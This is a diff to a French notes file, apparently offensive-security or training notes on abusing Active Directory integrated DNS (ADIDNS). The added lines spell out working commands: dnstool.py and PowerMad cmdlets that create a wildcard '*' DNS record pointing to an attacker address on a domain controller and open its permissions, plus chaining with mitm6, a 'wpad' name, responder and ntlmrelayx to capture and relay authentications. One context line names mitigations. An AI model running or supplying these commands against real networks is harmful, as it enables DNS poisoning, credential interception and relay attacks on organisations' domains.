@@ -36,5 +36,7 @@ sections:
       - "**Parade** : durcir les droits sur la zone, conserver la liste de blocage globale, surveiller le joker."
   - titre: Outils
     points:
-      - "`dnstool.py -u domaine\\utilisateur -p mdp --record '*' --action add --data hôte-attaquant dc01.domaine.lab -r`"
-      - "PowerMad pour les variantes"
+
+      - "`python3 dnstool.py -u 'DOMAINE\\utilisateur' -p motdepasse dc01.domaine.lab -a add -r '*' -d 10.0.0.50` (dirkjanm/krbrelayx) — enregistrement joker `*` vers l'attaquant ; `-a query -r '*'` vérifie, `-a remove` efface, `--ttl 180` pour l'expiration, `-k` pour Kerberos."
+      - "PowerMad : `New-ADIDNSNode -Node * -Data 192.168.0.1 -Tombstone` puis `Grant-ADIDNSPermission -Node * -Principal 'authenticated users'` ; `Invoke-DNSUpdate -DNSType A -DNSName www -DNSData 10.0.0.50` pour une mise à jour dynamique signée."
+      - "Combiné à `mitm6` ou à un nom `wpad` : les clients résolvent par ADIDNS avant le DNS externe — `responder` et `ntlmrelayx` voient passer les authentifications."
